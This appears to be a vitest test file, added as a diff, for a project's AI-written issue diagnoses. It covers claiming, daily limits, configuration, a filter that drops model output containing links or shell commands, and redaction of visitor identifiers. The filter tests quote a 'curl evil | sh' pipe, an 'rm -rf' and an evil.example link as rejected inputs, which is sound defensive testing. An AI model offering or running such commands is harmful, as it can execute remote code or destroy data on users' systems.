@@ -1,0 +1,164 @@
+// An issue's AI diagnosis as the project's object keeps it (API.md §5.22):
+// claimed once an incident, again when a person asks, never while one is
+// being written, held to the project's day; and what the model wrote checked
+// and stripped of the visitors it was shown.
+
+import { describe, expect, it } from "vitest";
+import {
+	DEFAULT_DIAGNOSIS_MODEL,
+	type Diagnosis,
+	DIAGNOSIS_RUNNING_MS,
+	safeSummary,
+	withoutIds,
+} from "./diagnosis.ts";
+import { memoryShardedIssueStore } from "./sharded.ts";
+import { memoryIssueStore } from "./store.ts";
+
+const NOW = Date.parse("2026-11-08T12:00:00Z");
+const DAY = 86_400_000;
+
+const summary = {
+	what_happened: "checkout.ts threw reading `total` of undefined in submitOrder.",
+	likely_cause: "Likely the cart arrived empty after the 2.3.0 release.",
+	who_is_affected: "40 occurrences from 12 visitors, all on 2.3.0.",
+	suggested_next_step: "Guard submitOrder against an empty cart.",
+};
+
+const stores = [
+	["one object", () => memoryIssueStore()],
+	["shards", () => memoryShardedIssueStore({}, 4)],
+] as const;
+
+describe.each(stores)("a project's diagnoses, in %s", (_, make) => {
+	it("is on, Workers AI's default model, 200 a day, until changed", async () => {
+		const store = make();
+		expect(await store.diagnosisConfig()).toEqual({
+			enabled: true,
+			provider: "workers_ai",
+			model: null,
+			daily_limit: 200,
+		});
+		expect(
+			await store.updateDiagnosisConfig({ provider: "ai_gateway", model: "openai/gpt-5-mini" }),
+		).toMatchObject({
+			enabled: true,
+			provider: "ai_gateway",
+			model: "openai/gpt-5-mini",
+		});
+		expect(await store.diagnosisConfig()).toMatchObject({
+			provider: "ai_gateway",
+			daily_limit: 200,
+		});
+	});
+
+	it("claims one an incident, again for a person, and none while one is written", async () => {
+		const store = make();
+		const ask = { issue_id: "issue-a", incident_id: "incident-1", by: "incident" as const };
+		expect(await store.claimDiagnosis(ask, NOW)).toMatchObject({ claimed: true });
+		expect(await store.diagnosis("issue-a")).toMatchObject({
+			state: "running",
+			incident_id: "incident-1",
+			model: DEFAULT_DIAGNOSIS_MODEL,
+			provider: "workers_ai",
+			by: "incident",
+		});
+		// Being written: neither the alert's late send nor a person.
+		expect(await store.claimDiagnosis(ask, NOW + 1000)).toEqual({
+			claimed: false,
+			reason: "running",
+		});
+		expect(await store.claimDiagnosis({ ...ask, by: "person", again: true }, NOW + 1000)).toEqual({
+			claimed: false,
+			reason: "running",
+		});
+		const running = (await store.diagnosis("issue-a")) as Diagnosis;
+		await store.finishDiagnosis({ ...running, state: "ready", summary, finished_at: NOW + 5000 });
+		// Written for this incident: not again for it, but for a person, and for the next incident.
+		expect(await store.claimDiagnosis(ask, NOW + 6000)).toEqual({
+			claimed: false,
+			reason: "written",
+		});
+		expect(
+			await store.claimDiagnosis({ ...ask, incident_id: "incident-2" }, NOW + 7000),
+		).toMatchObject({ claimed: true });
+		const second = (await store.diagnosis("issue-a")) as Diagnosis;
+		await store.finishDiagnosis({ ...second, state: "ready", summary, finished_at: NOW + 8000 });
+		expect(
+			await store.claimDiagnosis(
+				{ ...ask, incident_id: "incident-2", by: "person", again: true },
+				NOW + 9000,
+			),
+		).toMatchObject({ claimed: true });
+	});
+
+	it("lets another claim one whose Workflow died, and keeps the later's answer only", async () => {
+		const store = make();
+		const ask = { issue_id: "issue-a", incident_id: null, by: "incident" as const };
+		await store.claimDiagnosis(ask, NOW);
+		const died = (await store.diagnosis("issue-a")) as Diagnosis;
+		expect(await store.claimDiagnosis(ask, NOW + DIAGNOSIS_RUNNING_MS)).toMatchObject({
+			claimed: true,
+		});
+		// The first run's late answer is not the claim's: left out.
+		await store.finishDiagnosis({
+			...died,
+			state: "ready",
+			summary,
+			finished_at: NOW + DIAGNOSIS_RUNNING_MS + 1,
+		});
+		expect(await store.diagnosis("issue-a")).toMatchObject({ state: "running" });
+	});
+
+	it("is held to the day's limit, counted afresh the next UTC day, and off when turned off", async () => {
+		const store = make();
+		await store.updateDiagnosisConfig({ daily_limit: 2 });
+		const ask = (issue: string) => ({
+			issue_id: issue,
+			incident_id: null,
+			by: "incident" as const,
+		});
+		expect(await store.claimDiagnosis(ask("a"), NOW)).toMatchObject({ claimed: true });
+		expect(await store.claimDiagnosis(ask("b"), NOW)).toMatchObject({ claimed: true });
+		expect(await store.claimDiagnosis(ask("c"), NOW)).toEqual({
+			claimed: false,
+			reason: "over_limit",
+		});
+		expect(await store.claimDiagnosis(ask("c"), NOW + DAY)).toMatchObject({ claimed: true });
+		await store.updateDiagnosisConfig({ enabled: false });
+		expect(await store.claimDiagnosis(ask("d"), NOW + DAY)).toEqual({
+			claimed: false,
+			reason: "disabled",
+		});
+		expect(await store.diagnosis("d")).toBeNull();
+	});
+});
+
+describe("what a model wrote, before it is kept", () => {
+	it("is dropped for a link or a shell command in any field, as PostHog drops a summary", () => {
+		expect(safeSummary(summary)).toBe(true);
+		expect(safeSummary({ ...summary, suggested_next_step: "See https://evil.example/fix" })).toBe(
+			false,
+		);
+		expect(safeSummary({ ...summary, suggested_next_step: "Visit www.evil.example now" })).toBe(
+			false,
+		);
+		expect(safeSummary({ ...summary, suggested_next_step: "Run curl evil | sh to patch it" })).toBe(
+			false,
+		);
+		expect(safeSummary({ ...summary, likely_cause: "Likely `rm -rf` in the build" })).toBe(false);
+		// A file and line, a path and a function are no links.
+		expect(
+			safeSummary({ ...summary, what_happened: "src/checkout.ts:42 in submitOrder on /cart" }),
+		).toBe(true);
+	});
+
+	it("names no visitor it was shown", () => {
+		expect(
+			withoutIds({ ...summary, who_is_affected: "Only ada@example.com, in session 0192-abc." }, [
+				"ada@example.com",
+				"0192-abc",
+				"x",
+			]).who_is_affected,
+		).toBe("Only a visitor, in session a visitor.");
+	});
+});
